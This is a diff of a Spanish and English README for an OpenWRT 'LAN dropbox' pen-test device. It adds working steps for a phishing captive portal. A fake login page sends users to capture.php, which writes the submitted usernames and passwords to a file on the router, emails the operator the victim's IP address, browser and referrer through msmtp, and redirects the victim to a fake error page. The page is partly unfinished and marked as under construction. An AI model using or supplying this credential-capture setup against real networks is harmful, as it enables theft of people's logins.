@@ -398,40 +398,52 @@ Para capturar las credenciales enviadas, utilizo el siguiente código para el fo
 </form>
 
 ```
+This presentation page is served from the NoDogSplash server (/etc/nodegsplash/htdocs/) using port 2050. After a user enters their credentials and sends them, window.location redirects the user to capture.php that is served from the default value of OpenWRT uHTTPd server (/www/) on port 80. Sending credentials to our capture.php page now gives us the ability to use PHP to perform the actions we want. As an example, I want to store the credentials in the router and send me an email to notify me once the credentials have been captured.
+### To write to a local file I use the PHP fwrite function:
+```console
+$username = $_GET["username"];
+$password = $_GET["password"];
+$redir = "http://192.168.0.1/splash_error.html";
+$file = fopen("stored.txt", "a");
+fwrite($file, "Username: " . $username . "\n" . "Password: " . $password . "\n\n");
+fclose($file);
+```
+### To send an alert by email, install msmtp on the router by executing the command:
+```console
+opkg install msmtp 
+```
+### Once installed, edit the configuration file /etc/msmtprc to include mail host information:
+![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/mail.png)
+
+El archivo `php.ini` se debe editar para incluir la línea `sendmail_path = "/usr/bin/msmtp -C /etc/msmtprc`. 
+
+The following code in `capture.php` to send an alert by email with certain information about the client and redirect them to a fake error page:
 
 ```console
-
+$ip = $_SERVER['REMOTE_ADDR'];
+$browser = $_SERVER['HTTP_USER_AGENT'];
+$referrer = $_SERVER['HTTP_REFERER'];
 ```
 
-```console
-
-```
-
-```console
-
-```
-
-```console
-
-```
-
-```console
-
-```
-
-```console
-
-```
-
-```console
-
-```
-
-```console
-
-```
+The final result is an email alert and the credentials that are stored in a local file on the router:
+![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/pas.png)
 
 
+
+
+
+--------------------              en        construccion              --------------------
+
+
+
+
+
+
+Fuentes:
+https://wiki.openwrt.org/doc/howto/extroot
+https://medium.com/@tomac/a-15-openwrt-based-diy-pen-test-dropbox-26a98a5fa5e5
+http://www.rationallyparanoid.com/articles/tcpdump.html
+https://www.bettercap.org/legacy/
 
 
 
